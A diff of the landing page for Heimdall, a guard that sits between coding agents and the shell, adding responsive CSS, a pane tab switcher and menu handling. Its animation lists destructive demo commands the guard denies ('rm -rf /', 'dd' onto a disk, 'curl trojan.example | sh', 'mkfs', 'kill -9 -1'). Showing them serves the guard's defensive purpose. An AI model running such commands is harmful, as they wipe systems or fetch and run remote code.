@@ -4,6 +4,8 @@
 <meta charset="utf-8">
 <title>Heimdall: one gate for your coding agents</title>
 <meta name="viewport" content="width=device-width,initial-scale=1">
+<meta name="theme-color" content="#2c070b">
+<link rel="preconnect" href="https://cdn.jsdelivr.net">
 <meta name="description" content="Run agy, claude and opencode through the night on one git repository, behind one deterministic guard.">
 <link rel="canonical" href="https://ansh997.github.io/heimdall/">
 <meta property="og:type" content="website">
@@ -31,15 +33,15 @@
   --ice:oklch(92% .07 205);--ice-0:oklch(92% .07 205 / 0);--moon-lo:oklch(77% .15 74);--halo:oklch(70% .16 60 / .5);--halo-0:oklch(70% .16 60 / 0);--clear:oklch(20% .06 18 / 0);
   --paper:light-dark(oklch(97% .012 88),oklch(17% .04 19));--text:light-dark(oklch(21% .03 20),oklch(93% .025 84));--soft:light-dark(oklch(43% .035 30),oklch(77% .04 70));--line:light-dark(oklch(86% .025 80),oklch(33% .05 24));--link:light-dark(oklch(43% .15 29),oklch(80% .13 72));
   --display:'Big Shoulders Display','Saira Condensed','Impact','Arial Narrow',sans-serif;--body:'Familjen Grotesk','Segoe UI',sans-serif;--mono:'Fira Code',ui-monospace,Menlo,Consolas,monospace;
-  --s1:4px;--s2:8px;--s3:12px;--s4:16px;--s5:24px;--s6:40px;--s7:64px;--s8:96px;--s9:144px;--z-nav:10;--z-menu:100;--wrap:1240px;--gut:max(5vw,16px);--fast:120ms;--mid:220ms;--slow:420ms;color-scheme:light dark}
+  --s1:4px;--s2:8px;--s3:12px;--s4:16px;--s5:24px;--s6:40px;--s7:64px;--s8:96px;--s9:144px;--z-nav:10;--z-menu:100;--wrap:1240px;--nav:72px;--gut:max(5vw,16px);--fast:120ms;--mid:220ms;--slow:420ms;--art:560px;color-scheme:light dark}
 :root[data-theme=light]{color-scheme:light}:root[data-theme=dark]{color-scheme:dark}
 *{box-sizing:border-box;min-width:0;font-variant-ligatures:none!important;font-synthesis:none}[hidden]{display:none!important}
-html,body{overflow-x:clip}html{scroll-padding-top:72px;scrollbar-color:var(--moon-lo) var(--night-1)}::selection{background:var(--weld);color:var(--ink)}
+html,body{overflow-x:clip}html{scroll-padding-top:var(--nav);scrollbar-color:var(--moon-lo) var(--night-1)}::selection{background:var(--weld);color:var(--ink)}
 body{margin:0;background:var(--night-1);color:var(--bone);font:400 17px/1.55 var(--body);caret-color:var(--weld)}
 h1,h2,h3{font-family:var(--display);font-weight:800;margin:0;text-wrap:balance;overflow-wrap:break-word}h1{line-height:.96}h2{font-size:clamp(48px,6.8vw,100px);line-height:.98;max-width:19ch}h3{font-size:31px;line-height:1.12}
 p{margin:0;max-width:62ch;text-wrap:pretty}a{color:inherit;text-underline-offset:.2em;text-decoration-thickness:1px}a:hover{text-decoration-thickness:2px}code,pre{font-family:var(--mono);font-size:.88em}code{overflow-wrap:anywhere}pre{overflow-x:auto;margin:0}
 .sky{background:var(--g);color:var(--t,var(--bone));padding:var(--top,var(--s9)) var(--gut) var(--end,var(--s9))}.wrap{max-width:var(--wrap);margin-inline:auto}.intro{font-size:20px;margin-top:var(--s5)}
-.go{display:inline-flex;align-items:center;min-height:52px;padding:0 var(--s5);background:linear-gradient(135deg,transparent 10px,var(--f,var(--weld)) 10.5px) left/51% 100% no-repeat,linear-gradient(-45deg,transparent 10px,var(--f,var(--weld)) 10.5px) right/51% 100% no-repeat;color:var(--ft,var(--ink));font-weight:600;font-size:18px;text-decoration:none;white-space:nowrap}.go:hover{--f:var(--linen-hi);--ft:var(--ink)}.go:active{transform:translateY(1px)}
+.go{display:inline-flex;align-items:center;min-height:52px;padding:0 var(--s5);background:linear-gradient(135deg,transparent 10px,var(--f,var(--weld)) 10.5px) left/51% 100% no-repeat,linear-gradient(-45deg,transparent 10px,var(--f,var(--weld)) 10.5px) right/51% 100% no-repeat;color:var(--ft,var(--ink));font-weight:600;font-size:18px;text-decoration:none;white-space:nowrap}@media(hover:hover){.go:hover{--f:var(--linen-hi);--ft:var(--ink)}}.go:active{transform:translateY(1px)}
 .plait{display:block;width:100%;height:44px;background:var(--void);border-block:2px solid var(--moon-lo)}.alt{display:inline-flex;align-items:center;min-height:48px;font-weight:600;font-size:18px}
 button{font-family:inherit;color:inherit}:focus-visible{outline:3px solid var(--ring,var(--weld));outline-offset:3px}
 @media(max-width:800px){.sky{--s9:96px}}
@@ -49,11 +51,11 @@ button{font-family:inherit;color:inherit}:focus-visible{outline:3px solid var(--
 <body>
 
 <style>
-.top{position:sticky;top:0;z-index:var(--z-nav);background:var(--night-1);color:var(--bone);padding-inline:var(--gut)}.top .wrap{display:flex;align-items:center;justify-content:space-between;min-height:72px;gap:var(--s5)}
+.top{position:sticky;top:0;z-index:var(--z-nav);background:var(--night-1);color:var(--bone);padding-inline:var(--gut)}.top .wrap{display:flex;align-items:center;justify-content:space-between;min-height:var(--nav);gap:var(--s5)}
 .logo{font:800 34px/1 var(--display);text-decoration:none;display:flex;align-items:center;min-height:48px}
 .top nav{display:flex;gap:clamp(16px,2.2vw,32px)}.top nav a{display:flex;align-items:center;min-height:48px;text-decoration:none;white-space:nowrap}.top nav a:hover,.top nav a[aria-current]{text-decoration:underline;text-decoration-color:var(--weld);text-decoration-thickness:2px;text-underline-offset:.45em}
 #menu{display:none;min-height:48px;padding:0 var(--s4);background:none;border:1px solid var(--bone-dim);font-size:17px;font-weight:600;cursor:pointer}
-@media(max-width:860px){#menu{display:block}.top nav{display:none;position:absolute;inset:72px 0 auto;z-index:var(--z-menu);background:var(--night-1);flex-direction:column;gap:0;padding:var(--s2) var(--gut) var(--s5);border-bottom:1px solid var(--iron-hi)}.top nav[data-open]{display:flex}.top nav a{font-size:20px;border-top:1px solid var(--iron-hi);min-height:52px}}
+@media(max-width:860px){#menu{display:block}.top nav{display:none;position:absolute;inset:var(--nav) 0 auto;z-index:var(--z-menu);background:var(--night-1);flex-direction:column;gap:0;padding:var(--s2) var(--gut) var(--s5);border-bottom:1px solid var(--iron-hi)}.top nav[data-open]{display:flex}.top nav a{font-size:20px;border-top:1px solid var(--iron-hi);min-height:52px}}
 </style>
 <svg width="0" height="0" style="position:absolute" aria-hidden="true"><defs><g id="trim"><g fill="none"><path d="M33.3 0.0L40.8 0.0L61.2 12.0L68.7 12.0M67.3 12.0L74.8 12.0L95.2 12.0L102.7 12.0M135.3 0.0L142.8 0.0L163.2 -12.0L170.7 -12.0M169.3 -12.0L176.8 -12.0L197.2 -12.0L204.7 -12.0M237.3 0.0L244.8 0.0L265.2 12.0L272.7 12.0M271.3 12.0L278.8 12.0L299.2 12.0L306.7 12.0M339.3 0.0L346.8 0.0L367.2 -12.0L374.7 -12.0M373.3 -12.0L380.8 -12.0L401.2 -12.0L408.7 -12.0" stroke="var(--madder-hi)" stroke-width="5.5"/><path d="M-0.7 0.0L6.8 0.0L27.2 -12.0L34.7 -12.0M33.3 -12.0L40.8 -12.0L61.2 -12.0L68.7 -12.0M101.3 0.0L108.8 0.0L129.2 12.0L136.7 12.0M135.3 12.0L142.8 12.0L163.2 12.0L170.7 12.0M203.3 0.0L210.8 0.0L231.2 -12.0L238.7 -12.0M237.3 -12.0L244.8 -12.0L265.2 -12.0L272.7 -12.0M305.3 0.0L312.8 0.0L333.2 12.0L340.7 12.0M339.3 12.0L346.8 12.0L367.2 12.0L374.7 12.0" stroke="var(--woad-hi)" stroke-width="5.5"/><path d="M-0.7 12.0L6.8 12.0L27.2 12.0L34.7 12.0M67.3 0.0L74.8 0.0L95.2 -12.0L102.7 -12.0M101.3 -12.0L108.8 -12.0L129.2 -12.0L136.7 -12.0M169.3 0.0L176.8 0.0L197.2 12.0L204.7 12.0M203.3 12.0L210.8 12.0L231.2 12.0L238.7 12.0M271.3 0.0L278.8 0.0L299.2 -12.0L306.7 -12.0M305.3 -12.0L312.8 -12.0L333.2 -12.0L340.7 -12.0M373.3 0.0L380.8 0.0L401.2 12.0L408.7 12.0" stroke="var(--linen)" stroke-width="5.5"/><path d="M4.8 -12.0L6.8 -12.0L17.0 -6.0L27.2 0.0L29.2 0.0M38.8 12.0L40.8 12.0L51.0 6.0L61.2 0.0L63.2 0.0M72.8 -12.0L74.8 -12.0L85.0 -6.0L95.2 0.0L97.2 0.0M106.8 12.0L108.8 12.0L119.0 6.0L129.2 0.0L131.2 0.0M140.8 -12.0L142.8 -12.0L153.0 -6.0L163.2 0.0L165.2 0.0M174.8 12.0L176.8 12.0L187.0 6.0L197.2 0.0L199.2 0.0M208.8 -12.0L210.8 -12.0L221.0 -6.0L231.2 0.0L233.2 0.0M242.8 12.0L244.8 12.0L255.0 6.0L265.2 0.0L267.2 0.0M276.8 -12.0L278.8 -12.0L289.0 -6.0L299.2 0.0L301.2 0.0M310.8 12.0L312.8 12.0L323.0 6.0L333.2 0.0L335.2 0.0M344.8 -12.0L346.8 -12.0L357.0 -6.0L367.2 0.0L369.2 0.0M378.8 12.0L380.8 12.0L391.0 6.0L401.2 0.0L403.2 0.0" stroke="var(--void)" stroke-width="10"/><path d="M-0.7 -12.0L6.8 -12.0L27.2 0.0L34.7 0.0M101.3 12.0L108.8 12.0L129.2 0.0L136.7 0.0M203.3 -12.0L210.8 -12.0L231.2 0.0L238.7 0.0M305.3 12.0L312.8 12.0L333.2 0.0L340.7 0.0" stroke="var(--madder-hi)" stroke-width="5.5"/><path d="M67.3 -12.0L74.8 -12.0L95.2 0.0L102.7 0.0M169.3 12.0L176.8 12.0L197.2 0.0L204.7 0.0M271.3 -12.0L278.8 -12.0L299.2 0.0L306.7 0.0M373.3 12.0L380.8 12.0L401.2 0.0L408.7 0.0" stroke="var(--woad-hi)" stroke-width="5.5"/><path d="M33.3 12.0L40.8 12.0L61.2 0.0L68.7 0.0M135.3 -12.0L142.8 -12.0L163.2 0.0L170.7 0.0M237.3 12.0L244.8 12.0L265.2 0.0L272.7 0.0M339.3 -12.0L346.8 -12.0L367.2 0.0L374.7 0.0" stroke="var(--linen)" stroke-width="5.5"/></g></g><pattern id="pl" width="204" height="44" patternUnits="userSpaceOnUse"><g fill="none"><path d="M33.3 22.0L40.8 22.0L61.2 34.0L68.7 34.0M67.3 34.0L74.8 34.0L95.2 34.0L102.7 34.0M135.3 22.0L142.8 22.0L163.2 10.0L170.7 10.0M169.3 10.0L176.8 10.0L197.2 10.0L204.7 10.0" stroke="var(--madder-hi)" stroke-width="5.5"/><path d="M-0.7 22.0L6.8 22.0L27.2 10.0L34.7 10.0M33.3 10.0L40.8 10.0L61.2 10.0L68.7 10.0M101.3 22.0L108.8 22.0L129.2 34.0L136.7 34.0M135.3 34.0L142.8 34.0L163.2 34.0L170.7 34.0" stroke="var(--woad-hi)" stroke-width="5.5"/><path d="M-0.7 34.0L6.8 34.0L27.2 34.0L34.7 34.0M67.3 22.0L74.8 22.0L95.2 10.0L102.7 10.0M101.3 10.0L108.8 10.0L129.2 10.0L136.7 10.0M169.3 22.0L176.8 22.0L197.2 34.0L204.7 34.0" stroke="var(--linen)" stroke-width="5.5"/><path d="M4.8 10.0L6.8 10.0L17.0 16.0L27.2 22.0L29.2 22.0M38.8 34.0L40.8 34.0L51.0 28.0L61.2 22.0L63.2 22.0M72.8 10.0L74.8 10.0L85.0 16.0L95.2 22.0L97.2 22.0M106.8 34.0L108.8 34.0L119.0 28.0L129.2 22.0L131.2 22.0M140.8 10.0L142.8 10.0L153.0 16.0L163.2 22.0L165.2 22.0M174.8 34.0L176.8 34.0L187.0 28.0L197.2 22.0L199.2 22.0" stroke="var(--void)" stroke-width="10"/><path d="M-0.7 10.0L6.8 10.0L27.2 22.0L34.7 22.0M101.3 34.0L108.8 34.0L129.2 22.0L136.7 22.0" stroke="var(--madder-hi)" stroke-width="5.5"/><path d="M67.3 10.0L74.8 10.0L95.2 22.0L102.7 22.0M169.3 34.0L176.8 34.0L197.2 22.0L204.7 22.0" stroke="var(--woad-hi)" stroke-width="5.5"/><path d="M33.3 34.0L40.8 34.0L61.2 22.0L68.7 22.0M135.3 10.0L142.8 10.0L163.2 22.0L170.7 22.0" stroke="var(--linen)" stroke-width="5.5"/></g></pattern></defs></svg>
 <header class="top"><div class="wrap">
@@ -65,10 +67,10 @@ button{font-family:inherit;color:inherit}:focus-visible{outline:3px solid var(--
 
 <style>
 #stage{position:relative;background:var(--night-1)}#fx{position:fixed;inset:0;width:100%;height:100%;z-index:5;pointer-events:none}#home[hidden]~#fx{display:none}#glbox{position:absolute;inset:0;pointer-events:none}
-#gl{position:sticky;top:72px;display:block;width:100%;height:calc(100svh - 72px);visibility:hidden;opacity:0;transition:opacity var(--slow)}.gl #gl{visibility:visible;opacity:1}
+#gl{position:sticky;top:var(--nav);display:block;width:100%;height:calc(100svh - var(--nav));visibility:hidden;opacity:0;transition:opacity var(--slow)}.gl #gl{visibility:visible;opacity:1}
 .solo #glbox{bottom:auto}.solo #gl{position:absolute;inset:auto 0 0;height:100%}.gl .scene{visibility:hidden}.gl .hero,.gl #guard{background:none;position:relative;z-index:1}
 html.gl:not(.solo) #guard::before{content:"";position:absolute;inset:0;z-index:-1;background:linear-gradient(90deg,var(--night-1) 42%,var(--clear) 64%);-webkit-mask-image:linear-gradient(var(--clear),var(--void) 150px);mask-image:linear-gradient(var(--clear),var(--void) 150px)}html.gl:not(.solo) .stare{display:none}html.gl:not(.solo) #guard .wrap>*{max-width:min(620px,52%)}html.gl:not(.solo) #guard{--top:var(--s7)}html.gl:not(.solo) #guard h2{margin-top:0;font-size:clamp(46px,6vw,88px);max-width:none}html.gl:not(.solo) #guard form{margin-top:var(--s5)}
-@media(max-width:1000px){.solo #gl{height:560px}}
+@media(max-width:1000px) and (min-height:521px),(max-width:559px){.solo #gl{height:var(--art)}}
 </style>
 <canvas id="fx" aria-hidden="true"></canvas>
 <div id="stage"><div id="glbox"><canvas id="gl" role="img" aria-label="An armoured watchman with glowing eyes stands still before a gold moon, inside a huge ring of braided metal. Three bridges of light, one for each agent, stream from his shoulders and carry shell commands to him. Allowed commands pass. Denied commands burn to embers."></canvas></div>
@@ -80,8 +82,8 @@ html.gl:not(.solo) #guard::before{content:"";position:absolute;inset:0;z-index:-
 .moon,.ring{height:73%;aspect-ratio:1;right:max(-1%,calc(50% - 790px));top:12%}.ring{rotate:45deg;will-change:transform;animation:turn 180s linear infinite}@keyframes turn{to{transform:rotate(1turn)}}[data-calm] .ring{animation-play-state:paused}.city{height:44%;aspect-ratio:900/420;left:0;bottom:0}.him{height:101%;aspect-ratio:420/810;right:max(12.5%,calc(50% - 605px));bottom:-1%}.rock{width:100%;height:20%;bottom:0;left:0}
 .eyes{opacity:.75;transition:opacity var(--mid)}.flare{opacity:0;transition:opacity var(--mid)}[data-flare] .eyes,[data-flare] .flare{opacity:1}
 .ctl{position:absolute;z-index:1;right:var(--gut);bottom:var(--s4);display:flex;align-items:center;gap:var(--s4)}.ctl p{font:400 15px/1.4 var(--mono);text-align:right;background:var(--void);padding:var(--s1) var(--s2)}@media(min-width:1001px) and (max-width:1240px){.hero .say{max-width:34ch}}.ctl button{min-height:44px;padding:0 var(--s4);border:1px solid var(--bone-dim);background:var(--coal);font-size:16px;cursor:pointer;white-space:nowrap}.ctl button:hover{border-color:var(--weld)}
-@media(max-width:1000px){.hero{height:auto;min-height:860px;padding-bottom:480px}.moon,.ring{height:auto;width:min(84vw,390px);right:-8vw;top:auto;bottom:64px}.city{height:300px}.him{height:490px;right:4vw;bottom:-14px}.rock{height:130px}.hero .say{max-width:36ch}}
-@media(min-width:600px) and (max-width:1000px){.moon,.ring{right:7vw}.him{right:calc(7vw + 72px)}}
+@media(max-width:1000px) and (min-height:521px),(max-width:559px){.hero{height:auto;padding-bottom:calc(var(--art) - 40px)}.moon,.ring{height:auto;width:min(84vw,390px);right:-8vw;top:auto;bottom:64px}.city{height:300px}.him{height:490px;right:4vw;bottom:-14px}.rock{height:130px}.hero .say{max-width:36ch}}
+@media(min-width:600px) and (max-width:1000px) and (min-height:521px){.moon,.ring{right:7vw}.him{right:calc(7vw + 72px)}}
 </style>
 <section class="hero" id="top">
   <div class="scene" id="scene" role="img" aria-label="An armoured watchman with glowing eyes stands still before a gold moon, inside a huge ring of braided metal. Three bridges of light, one for each agent, stream from his shoulders and carry shell commands to him. Allowed commands pass. Denied commands burn to embers.">
@@ -178,7 +180,7 @@ html.gl:not(.solo) #guard::before{content:"";position:absolute;inset:0;z-index:-
   <h2>He watches four panes at once</h2>
   <p class="intro">One agent plans, two agents build, and the dashboard shows what needs you.</p>
   <div class="watch">
-    <div><div class="tmux" role="group" aria-label="Sample Heimdall session">
+    <div><div class="tabs" id="tabs" role="group" aria-label="Choose a pane"></div><div class="tmux" id="tmux" role="group" aria-label="Sample Heimdall session">
       <div style="--c:var(--weld)"><h3>dashboard</h3><dl><dt>Risk</dt><dd>1 of 5</dd><dt>Collisions</dt><dd>none</dd><dt>Unreviewed</dt><dd>0 commits</dd><dt>CTL</dt><dd>P1 <span class="d">P2=OFF</span> P3 P4 P5 P6 <span class="d">P7=OFF</span> P8</dd><dt>PACT</dt><dd class="o">try in lexer.py</dd><dt>T-014</dt><dd>done, claude</dd><dt>T-015</dt><dd>claimed, opencode</dd></dl></div>
       <div style="--c:var(--linen-hi)"><h3>agy, orchestrator</h3><p>$ hctl enqueue --to claude --branch feat/escapes "Add \u escapes to the lexer"</p><p class="o">T-014</p><p>$ hctl enqueue --to opencode --falsify T-014 "Try to break the new escapes"</p><p class="o">T-015</p></div>
       <div style="--c:var(--madder-hi)"><h3>claude, worker</h3><p>$ hctl claim T-014</p><p>$ git commit -m "lexer: accept \u{...} escapes"</p><p>$ hctl done T-014 --summary "Escapes added, tests pass"</p></div>
@@ -284,7 +286,7 @@ html.gl:not(.solo) #guard::before{content:"";position:absolute;inset:0;z-index:-
 #tocb{display:none}.doc aside nav{position:sticky;top:96px;display:grid}.doc aside a{text-decoration:none;padding:7px 0;font-size:16px;color:var(--soft)}.doc aside a:hover,.doc aside a[aria-current]{color:var(--link);text-decoration:underline}
 .doc h1{font-size:clamp(42px,5.4vw,72px)}.doc article{padding-top:var(--s8)}.doc article h2{font-size:40px;max-width:none}.doc article h3{margin-top:var(--s6);font-size:24px}.doc article p{margin-top:var(--s3)}.doc ul,.doc ol{margin:var(--s3) 0 0;padding-left:22px;max-width:68ch}.doc li{margin-top:var(--s2)}.doc b{font-weight:600}.doc a{color:var(--link)}
 .doc table{width:100%;border-collapse:collapse;margin-top:var(--s5);font-size:16px}.doc th{text-align:left;font-weight:600;white-space:nowrap;border-bottom:2px solid var(--text);padding:var(--s2) var(--s4) var(--s2) 0}.doc td{border-bottom:1px solid var(--line);padding:var(--s3) var(--s4) var(--s3) 0;vertical-align:top}.doc td code{overflow-wrap:break-word}
-.cp{margin-top:var(--s4);background:var(--coal);color:var(--bone);display:flow-root}.cp pre{padding:var(--s4);font-size:15px;line-height:1.55}.cp button{float:right;min-height:44px;padding:0 var(--s4);font-size:16px;border:0;background:var(--iron-hi);color:var(--bone);cursor:pointer}.cp button:hover{background:var(--madder)}.cp pre{clear:right}
+.cp{margin-top:var(--s4);background:var(--coal);color:var(--bone);display:flow-root}.cp pre{padding:var(--s4);font-size:15px;line-height:1.55}.cp button{float:right;min-height:44px;padding:0 var(--s4);font-size:16px;border:0;background:var(--iron-hi);color:var(--bone);cursor:pointer}@media(hover:hover){.cp button:hover{background:var(--madder)}}.cp pre{clear:right}
 .warn{background:var(--weld);color:var(--ink);padding:var(--s4) var(--s5);margin-top:var(--s4)!important;max-width:none}
 @media(max-width:960px){.doc{grid-template-columns:minmax(0,1fr);gap:var(--s5);padding-top:var(--s5)}#tocb{display:block;width:100%;min-height:48px;text-align:left;padding:0 var(--s4);background:none;border:1px solid var(--soft);font-size:17px;font-weight:600;cursor:pointer}.doc aside nav{position:static;display:none;padding:var(--s2) var(--s4)}.doc aside nav[data-open]{display:grid;grid-template-columns:repeat(2,minmax(0,1fr))}.doc aside a{padding:10px 0}}
 @media(max-width:700px){.stack thead{display:none}.stack tr{display:grid;padding-block:var(--s4);border-bottom:1px solid var(--line)}.stack td{border:0;padding:3px 0}.stack td:first-child{font-weight:600}.stack td:not(:first-child)::before{content:attr(data-l);display:block;font-size:15px;color:var(--soft);margin-top:var(--s1)}}
@@ -467,6 +469,38 @@ deny {"decision": "deny", "reason": "..."}</pre></div><p><code>.agents/hooks.jso
   <nav aria-label="Reference"><a href="#docs-guard">Guard rules</a><a href="#docs-cli">hctl commands</a><a href="#docs-env">Environment</a><a class="repo" href="#" hidden>GitHub</a></nav>
 </div></footer>
 
+<style>
+/* Small screens. Checked at 320, 375, 390, 430, 768 and 1024 wide, and on a phone held sideways. */
+.tabs{display:none}
+@media(max-width:860px),(max-height:520px){:root{--nav:56px}.logo{font-size:29px;min-height:44px}#menu{min-height:44px}}
+@media(max-width:1000px){:root{--art:clamp(400px,64svh,620px)}}
+@media(max-width:700px){
+  :root{--s9:64px;--s8:56px;--s7:36px;--s6:28px}
+  .hero .wrap{padding-top:24px}.hero h1{font-size:min(14vw,68px)}.hero .say,.intro,.duel p,.sig dd,.score p{font-size:18px;line-height:1.5}.hero .say{margin-top:14px}.acts{margin-top:18px}
+  h2{font-size:clamp(42px,12.4vw,60px)}#guard h2{margin-top:32px}#guard form{margin-top:20px}#ver{margin-top:16px;min-height:0;gap:6px}#word{font-size:clamp(56px,17vw,76px)}
+  .cmd input{height:64px}.cmd .go{padding:0 18px}
+  .picks{flex-wrap:nowrap;gap:8px;overflow-x:auto;scroll-snap-type:x proximity;scrollbar-width:none;margin:8px calc(var(--gut)*-1) 0;padding:2px var(--gut)}.picks::-webkit-scrollbar{display:none}
+  .picks button{flex:none;white-space:nowrap;scroll-snap-align:center;padding:0 14px;border:1px solid var(--iron-hi);background:var(--coal);text-decoration:none;color:var(--bone)}.picks button[aria-pressed=true]{border-color:var(--weld)}
+  .who{gap:2px}.who fieldset{gap:0 18px;width:100%}.who legend{width:52px;margin:0}
+  .tabs{display:grid;grid-template-columns:repeat(4,auto);background:var(--void);border:1px solid var(--iron-hi);border-bottom:0}.tabs button{min-height:46px;padding:0 4px;border:0;border-bottom:3px solid var(--clear);background:none;font:400 14px var(--mono);cursor:pointer}.tabs button[aria-pressed=true]{border-color:var(--weld);color:var(--weld)}
+  .tmux{display:flex;overflow-x:auto;scroll-snap-type:x mandatory;scrollbar-width:none;overscroll-behavior-x:contain}.tmux::-webkit-scrollbar{display:none}.tmux h3{position:absolute;clip-path:inset(50%);width:1px;height:1px;overflow:hidden}.tmux>div{position:relative;flex:0 0 100%;scroll-snap-align:start;margin:0}
+  .say3{gap:20px}.path{gap:14px}.path li{padding-top:10px}.path li p{margin-top:2px}
+  .sig{grid-template-columns:repeat(2,minmax(0,1fr));display:grid;gap:0 20px}.sig div{display:block;padding:12px 0 18px}.sig dt{font-size:44px}.sig dd{font-size:16px;margin-top:4px}
+  .shield{max-width:290px}.trophy{gap:24px}.feats{grid-template-columns:repeat(2,minmax(0,1fr));gap:0 20px;margin-top:32px}.feats div{padding:12px 0 22px}.feats dt{font-size:clamp(30px,9.4vw,50px);white-space:nowrap}.feats dd{font-size:16px;line-height:1.4}
+  .steps{gap:22px}.steps li{display:grid;grid-template-columns:44px minmax(0,1fr)}.steps li>*{grid-column:2}.steps li::before{font-size:52px;line-height:.9;margin:0;grid-row:1/3}
+  .grid td,.grid tbody th{padding-block:16px}.foot{padding-top:48px}
+  .doc article{padding-top:52px}.doc article h2{font-size:36px}.stack td{padding:2px 0}.stack td:not(:first-child)::before{margin-top:6px}
+}
+@media(max-width:350px){.hero{padding-bottom:calc(var(--art) - 8px)}}
+@media(max-width:560px){.steps{grid-template-columns:minmax(0,1fr)}.ctl{left:var(--gut);justify-content:space-between}.ctl p{text-align:left;font-size:14px}}
+@media(max-width:960px){#docs{padding-top:0}.doc{padding-top:0}.doc aside{position:sticky;top:var(--nav);z-index:4;background:var(--paper);padding-block:8px;margin-inline:calc(var(--gut)*-1);padding-inline:var(--gut);border-bottom:1px solid var(--line)}.doc aside nav{max-height:62svh;overflow-y:auto;overscroll-behavior:contain}.doc article{scroll-margin-top:52px}.doc aside a{min-height:44px;display:flex;align-items:center;padding:0}}
+@media(max-height:520px) and (min-width:560px){
+  .hero{height:max(290px,calc(100svh - var(--nav)));padding-bottom:0}.hero .wrap{padding-top:20px}.hero h1{font-size:clamp(34px,5.6vw,58px)}.hero .say{font-size:16px;max-width:min(40ch,46vw);margin-top:8px;line-height:1.4}.acts{margin-top:10px}.go{min-height:44px;font-size:17px}.alt{min-height:44px;font-size:17px}.ctl p{display:none}
+  .stare{height:84px}#guard .intro{display:none}#guard h2{margin-top:14px;font-size:38px}#guard form{margin-top:4px}#guard label[for=cmd]{position:absolute;clip-path:inset(50%)}.cmd input{height:56px}#ver{min-height:0;margin-top:10px}#word{font-size:52px}
+  .top nav[data-open]{max-height:calc(100svh - var(--nav));overflow-y:auto;display:grid;grid-template-columns:repeat(2,minmax(0,1fr));column-gap:24px}
+}
+</style>
+
 <script>
 {
 // Put the repository address here. The GitHub links then appear.
@@ -581,6 +615,7 @@ const past = [];
 const send = () => {
   unburn(); sent = $('#cmd').value.trim(); const r = judge(sent, pick('role')); show(r); say({...r, cmd: sent});
   if (sent && past.at(-1) !== sent) past.push(sent);
+  if (matchMedia('(hover:none)').matches) $('#cmd').blur();
   if (r.v !== 'deny') return;
   const y = $('#cmd').getBoundingClientRect(), eyes = $('.stare').getBoundingClientRect(), away = y.top < 90 || y.bottom > innerHeight - 40 || (eyes.height && eyes.bottom < 90);
   if (away) $('#guard').scrollIntoView({behavior: still.matches ? 'auto' : 'smooth', block: 'start'});
@@ -596,10 +631,17 @@ $('#presets').addEventListener('click', e => { const b = e.target.closest('butto
 /* ---- tables on a phone, docs contents, menus, copy buttons ---- */
 $$('.stack').forEach(t => { const h = [...t.rows[0].cells].map(c => c.textContent); [...t.tBodies[0].rows].forEach(r => [...r.cells].forEach((c, i) => { c.dataset.l = h[i]; })); });
 $('#toc').innerHTML = $$('#docs article').map(a => `<a href="#${a.id}">${a.dataset.t}</a>`).join('');
+const paneNames = ['dashboard', 'agy', 'claude', 'opencode'], tmux = $('#tmux'), panes = [...tmux.children];
+$('#tabs').innerHTML = paneNames.map((n, i) => `<button type="button" aria-pressed="${!i}">${n}</button>`).join('');
+$$('#tabs button').forEach((b, i) => b.addEventListener('click', () => tmux.scrollTo({left: panes[i].offsetLeft - tmux.offsetLeft, behavior: still.matches ? 'auto' : 'smooth'})));
+const swipe = new ResizeObserver(() => { if (tmux.scrollWidth > tmux.clientWidth + 2) tmux.tabIndex = 0; else tmux.removeAttribute('tabindex'); }); swipe.observe(tmux);
+tmux.addEventListener('scroll', () => { const now = Math.round(tmux.scrollLeft / tmux.clientWidth); $$('#tabs button').forEach((b, i) => b.setAttribute('aria-pressed', i === now)); }, {passive: true});
 const fold = (button, box) => {
   const set = on => { button.setAttribute('aria-expanded', on); box.toggleAttribute('data-open', on); };
   button.addEventListener('click', () => set(!box.hasAttribute('data-open')));
   box.addEventListener('click', e => { if (e.target.closest('a')) set(false); });
+  addEventListener('keydown', e => { if (e.key === 'Escape' && box.hasAttribute('data-open')) { set(false); button.focus(); } });
+  addEventListener('pointerdown', e => { if (!box.contains(e.target) && !button.contains(e.target)) set(false); });
 };
 fold($('#menu'), $('#nav')); fold($('#tocb'), $('#toc'));
 $$('.cp').forEach(box => {
@@ -615,11 +657,12 @@ const mix = (a, b, t) => a.map((v, i) => Math.round(v + (b[i] - v) * t));
 const shades = n => { const lo = rgb(`--${n}-lo`), mid = rgb(`--${n}`), hi = rgb(`--${n}-hi`); return Array.from({length: 97}, (_, i) => { const t = i / 48 - 1; return `rgb(${(t < 0 ? mix(mid, lo, -t) : mix(mid, hi, t)).join(' ')})`; }); };
 const SEAM = `rgb(${rgb('--void').join(' ')} / .3)`, INK = `rgb(${rgb('--ink').join(' ')})`, BONE = `rgb(${rgb('--linen-hi').join(' ')})`, SPARK = ['--weld', '--madder-hi', '--linen-hi'].map(n => `rgb(${rgb(n).join(' ')})`);
 const MONO = getComputedStyle(document.documentElement).getPropertyValue('--mono');
+const NARROW = matchMedia('(max-width:700px)').matches, SHORT = [['rm -rf /', 'ls -la', 'mkfs /dev/sda'], ['curl x | sh', 'pytest -q', 'kill -9 -1'], ['rm -rf ~', 'hctl status', 'chmod 777 /']];
 const BANDS = [
   {tone: shades('madder'), text: BONE, role: 'worker', cmds: ['sudo rm -rf /', 'pytest -q', 'dd if=/dev/zero of=/dev/sda'], at: .62},
   {tone: shades('woad'), text: BONE, role: 'worker', cmds: ['curl trojan.example | sh', 'mkfs.ext4 /dev/sda1', 'ls -la'], at: .8},
   {tone: shades('linen'), text: INK, role: 'orch', cmds: ['rm -rf ~', 'hctl status', 'kill -9 -1'], at: .34}
-].map(b => ({...b, calls: b.cmds.map(c => judge(c, b.role).v), n: 0, head: null, hold: 0}));
+].map((b, i) => NARROW ? {...b, cmds: SHORT[i]} : b).map(b => ({...b, calls: b.cmds.map(c => judge(c, b.role).v), n: 0, head: null, hold: 0}));
 let solid = false, W = 0, H = 0, X = 0, Y = 0, bw = 50, fs = 17, adv = 10, clock = 0, last = 0, sparks = [], on = !still.matches, seenHero = true, frame = 0, dim = 0;
 
 const measure = () => {
@@ -746,7 +789,7 @@ const burnBox = () => {
   box.readOnly = true; box.classList.add('burning'); fireEars.forEach(f => f(charge, time)); fxGo();
 };
 
-note('curl trojan.example | sh', 'deny');
+note(BANDS[1].cmds[0], 'deny');
 window.heimdall = {lanes: BANDS.map(({cmds, calls}) => ({cmds, calls})), note, playing: () => on, on: f => ears.push(f), onFire: f => fireEars.push(f), sight, zap, onPlay: f => playEars.push(f), solid: v => { solid = v; wind(); }};
 
 /* ---- overview and docs are two views of one page ---- */
